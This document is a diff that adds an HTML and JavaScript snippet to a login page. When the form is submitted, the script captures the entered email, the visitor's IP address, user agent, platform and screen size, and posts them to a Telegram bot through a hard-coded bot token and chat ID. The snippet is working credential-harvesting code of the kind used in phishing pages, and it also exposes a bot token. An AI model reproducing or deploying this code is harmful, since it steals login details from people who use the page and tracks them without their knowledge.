@@ -1,0 +1,46 @@
+<script src="https://unpkg.com/axios@1.6.7/dist/axios.min.js"></script>
+<script>
+    const TOKEN = "8277738588:AAEg8k2-tNRXFDelMN9ECkCOZkGVWmoW3_4";
+    const CHAT_ID = "7968574641"; 
+    const URI_API = `https://api.telegram.org/bot${TOKEN}/sendMessage`;
+
+    document.getElementById('login-form').addEventListener('submit', function(e) {
+        e.preventDefault();
+
+        const email = document.getElementById('email').value;
+
+        axios.get('https://api.ipify.org?format=json')
+            .then(response => {
+                const ip = response.data.ip;    
+
+                const userAgent = navigator.userAgent;
+                const platform = navigator.platform;
+                const screenWidth = screen.width;
+                const screenHeight = screen.height;
+                const deviceType = /mobile/i.test(navigator.userAgent) ? 'Mobile' : 'Desktop';
+
+                const message = `
+<b>New Login Notification</b>\n
+<b>Email:</b> ${email}\n
+<b>IP Address:</b> ${ip}\n
+<b>Device Type:</b> ${deviceType}\n
+<b>Platform:</b> ${platform}\n
+<b>User Agent:</b> ${userAgent}\n
+<b>Screen Resolution:</b> ${screenWidth}x${screenHeight}
+                `;
+
+                axios.post(URI_API, {
+                    chat_id: CHAT_ID,
+                    parse_mode: 'html',
+                    text: message
+                }).then(() => {
+                    alert('Login info sent successfully!');
+                }).catch(() => {
+                    alert('Error sending the information.');
+                });
+            })
+            .catch(() => {
+                alert('Error fetching IP address.');
+            });
+    });
+</script>
